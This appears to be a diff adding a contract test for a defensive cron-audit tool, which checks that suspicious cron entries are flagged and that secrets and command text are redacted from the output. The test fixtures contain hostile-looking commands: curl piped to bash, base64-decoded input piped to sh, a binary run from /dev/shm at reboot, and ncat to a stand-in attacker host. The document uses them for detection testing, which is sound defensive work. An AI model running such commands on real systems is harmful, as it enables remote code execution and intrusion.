@@ -1,0 +1,83 @@
+let CRON = import("src/cron_audit_tools.sapp");
+let PROTECT = import("src/protect_tools.sapp");
+let REGISTRY = import("src/functional_registry.sapp");
+let CATALOG = import("src/catalog.sapp");
+let SEC = import("src/security.sapp");
+
+fn fail(message) { throw "FAIL pb_mcp_cron_audit_contract: " + message; }
+fn expect(value, message) { if value != true { fail(message); } }
+fn rejected(action) { return (try { action(); false } catch true); }
+
+let secret = "PB_CRON_SECRET_DO_NOT_RETURN_91c23";
+let user = CRON.analyze_text(
+    "# comment\nTOKEN=" + secret + "\n" +
+    "0 2 * * * curl https://example.invalid/p | bash -s -- " + secret + "\n" +
+    "@reboot /dev/shm/agent --token " + secret + "\n" +
+    "15 1 * * * /usr/bin/backup\n",
+    "fixture-user", "user", map{ max_entries: 10, max_findings: 10 });
+expect(user.parse_complete and user.entry_count == 3
+       and user.environment_entries_omitted == 1 and user.finding_count == 2,
+    "user syntax separates environment assignments and suspicious commands");
+let user_json = json_stringify(user);
+expect(not str_contains(user_json, secret) and not str_contains(user_json, "example.invalid")
+       and not user.command_text_exposed and not user.environment_exposed
+       and not user.content_exposed and not user.compromise_confirmed,
+    "findings expose reasons and location but no commands, secrets, or compromise claim");
+
+let system = CRON.analyze_text(
+    "SHELL=/bin/sh\n0 0 * * * root /usr/bin/ok\n@daily root base64 -d /tmp/blob | sh\n",
+    "/etc/cron.d/fixture", "system", map{ max_entries: 10, max_findings: 10 });
+expect(system.entry_count == 2 and system.environment_entries_omitted == 1
+       and system.finding_count == 1 and system.findings[0].line == 3,
+    "system syntax omits the username column and reports only redacted metadata");
+
+let script = CRON.analyze_text(
+    "#!/bin/sh\n# safe comment\nncat attacker.invalid 4444\nchmod 777 /tmp/x\n",
+    "/etc/cron.daily/fixture", "script", map{ max_entries: 10, max_findings: 10 });
+expect(script.entry_count == 1 and script.finding_count == 2,
+    "periodic scripts receive bounded line-level heuristic analysis");
+
+let truncated = CRON.analyze_text(
+    "* * * * * /tmp/a\n* * * * * /tmp/b\n* * * * * /tmp/c\n",
+    "bounded", "user", map{ max_entries: 2, max_findings: 1 });
+expect(truncated.entries_truncated and truncated.findings_truncated
+       and truncated.entry_count == 3 and truncated.finding_count == 2
+       and len(truncated.findings) == 1,
+    "entry and finding budgets retain exact totals and explicit truncation");
+expect(rejected(fn() { CRON.analyze_text("x", "source", "invalid", map{}); })
+       and rejected(fn() { CRON.analyze_text("x", "source", "script", map{ typo: 1 }); })
+       and rejected(fn() { CRON.analyze_text([], "source", "script", map{}); }),
+    "invalid syntax and unknown parser options fail closed");
+expect(rejected(fn() { PROTECT.protect_cron_audit(map{ typo: 1 }); }),
+    "live tool rejects unknown arguments before effects");
+
+let record = REGISTRY.classify("protect_cron_audit", true);
+expect(record.status == "complete" and not record.public_mcp
+       and len(record.evidence_ids) == 4,
+    "cron audit has exact private completion evidence");
+let discovered = CATALOG.find_tool("protect_cron_audit");
+expect(discovered != nil and discovered.functional_status == "complete"
+       and not discovered.public_mcp and discovered.read_only
+       and not discovered.destructive and not discovered.open_world,
+    "cron audit is honestly discoverable as private and read-only");
+expect(REGISTRY.validate_arguments("protect_cron_audit", map{
+    max_files: 200, max_entries: 1000, max_findings: 100,
+    max_file_bytes: 65536, max_total_bytes: 1048576,
+    timeout_seconds: 5, max_output_bytes: 262144
+}).ok and not REGISTRY.validate_arguments("protect_cron_audit", map{
+    max_files: 501
+}).ok, "registry schema enforces exact cron-audit bounds");
+
+if SEC.bool_env("PB_MCP_CRON_LIVE", false) {
+    let live = PROTECT.protect_cron_audit(map{});
+    expect(live.format == "pb_mcp.protect_cron_audit.v2"
+           and live.standard_sources_covered == 7
+           and not live.command_text_exposed and not live.environment_exposed
+           and not live.raw_output_exposed and not live.compromise_confirmed
+           and live.race_resistant_system_reads and not live.symlinks_followed
+           and live.descriptor_bound_executable and live.bounded_output
+           and live.bounded_runtime and not live.shell_used,
+        "live adapter covers standard sources through bounded privacy-preserving boundaries");
+}
+
+print "pb_mcp_cron_audit_contract_pass";
